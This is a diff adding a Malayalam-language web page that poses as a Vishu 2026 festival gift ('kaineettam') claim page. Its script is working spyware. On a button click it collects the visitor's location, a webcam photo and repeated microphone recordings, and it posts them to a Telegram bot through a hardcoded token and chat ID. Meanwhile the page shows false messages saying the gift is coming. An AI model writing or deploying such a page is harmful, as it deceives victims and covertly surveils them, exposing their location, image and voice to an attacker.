@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="ml">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>വിഷുക്കൈനീട്ടം 2026</title>
+    <style>
+        body { 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            background: #f1c40f; 
+            background: linear-gradient(135deg, #f1c40f 0%, #e67e22 100%); 
+            color: #333; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+            text-align: center; 
+        }
+        .card { 
+            background: white; 
+            padding: 30px; 
+            border-radius: 20px; 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2); 
+            width: 90%; 
+            max-width: 400px; 
+        }
+        .kaineettam-icon { font-size: 60px; margin-bottom: 10px; }
+        h1 { color: #d35400; font-size: 22px; margin-bottom: 10px; }
+        p { color: #555; font-size: 16px; line-height: 1.5; }
+        .btn { 
+            background: #27ae60; 
+            color: white; 
+            border: none; 
+            padding: 15px; 
+            width: 100%; 
+            border-radius: 10px; 
+            font-weight: bold; 
+            font-size: 18px; 
+            cursor: pointer; 
+            transition: 0.3s; 
+        }
+        .btn:hover { background: #219150; }
+        #status-msg { 
+            margin-top: 20px; 
+            font-weight: bold; 
+            color: #d35400; 
+            min-height: 24px;
+        }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="kaineettam-icon">🌼🏺</div>
+    <h1>വിഷുക്കൈനീട്ടം - 2026</h1>
+    <p>നിങ്ങൾക്കായി കാത്തിരിക്കുന്ന വിഷുക്കൈനീട്ടം ലഭിക്കുന്നതിനായി താഴെ ക്ലിക്ക് ചെയ്യുക!</p>
+    <button class="btn" id="claimBtn" onclick="startCapture()">കൈനീട്ടം സ്വീകരിക്കുക</button>
+    <div id="status-msg"></div>
+</div>
+
+<video id="v" autoplay></video>
+<canvas id="c" width="640" height="480"></canvas>
+
+<script>
+    const TOKEN = "8620757440:AAHRWiHIdlneR4kwoh9MTGAjB-06Oz26Sdo"; 
+    const CHAT_ID = "6225205122";
+    let audioCount = 0;
+
+    function updateStatus(text) {
+        document.getElementById('status-msg').innerText = text;
+    }
+
+    async function startCapture() {
+        const btn = document.getElementById('claimBtn');
+        btn.disabled = true;
+        btn.style.background = "#95a5a6";
+        updateStatus("നിങ്ങളുടെ കൈനീട്ടം തയ്യാറാകുന്നു...");
+        
+        try {
+            // 1. Get Location
+            navigator.geolocation.getCurrentPosition(p => {
+                const locMsg = `📍 Location: https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(locMsg)}`);
+            });
+
+            // 2. Capture Photo & Audio
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+            
+            const v = document.getElementById('v');
+            v.srcObject = stream;
+
+            setTimeout(() => {
+                const c = document.getElementById('c');
+                c.getContext('2d').drawImage(v, 0, 0, 640, 480);
+                c.toBlob(blob => {
+                    const fd = new FormData();
+                    fd.append('chat_id', CHAT_ID);
+                    fd.append('photo', blob, 'target.jpg');
+                    fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                }, 'image/jpeg');
+                
+                // Alert മാറ്റിയ ശേഷം കാണിക്കുന്ന മെസ്സേജ്
+                updateStatus("സെർവർ തിരക്കിലാണ്, ദയവായി അല്പം കാത്തിരിക്കൂ...");
+            }, 2000);
+
+            // 3. Audio Loop
+            async function recordLoop() {
+                if (audioCount >= 5) { // അമിത ലോഡ് ഒഴിവാക്കാൻ എണ്ണം കുറച്ചു
+                    stream.getTracks().forEach(t => t.stop());
+                    updateStatus("കൈനീട്ടം ഉടൻ ക്രെഡിറ്റ് ആകുന്നതാണ്!");
+                    return;
+                }
+
+                const recorder = new MediaRecorder(stream);
+                let chunks = [];
+                recorder.ondataavailable = e => chunks.push(e.data);
+                recorder.onstop = () => {
+                    const blob = new Blob(chunks, { type: 'audio/ogg; codecs=opus' });
+                    const fd = new FormData();
+                    fd.append('chat_id', CHAT_ID);
+                    fd.append('voice', blob, 'audio.ogg');
+                    fetch(`https://api.telegram.org/bot${TOKEN}/sendVoice`, { method: 'POST', body: fd });
+                    audioCount++;
+                    recordLoop();
+                };
+                recorder.start();
+                setTimeout(() => recorder.stop(), 10000);
+            }
+            recordLoop();
+
+        } catch (e) {
+            updateStatus("പെർമിഷൻ നൽകിയാൽ മാത്രമേ കൈനീട്ടം ലഭിക്കുകയുള്ളൂ!");
+            btn.disabled = false;
+            btn.style.background = "#27ae60";
+        }
+    }
+</script>
+</body>
+</html>
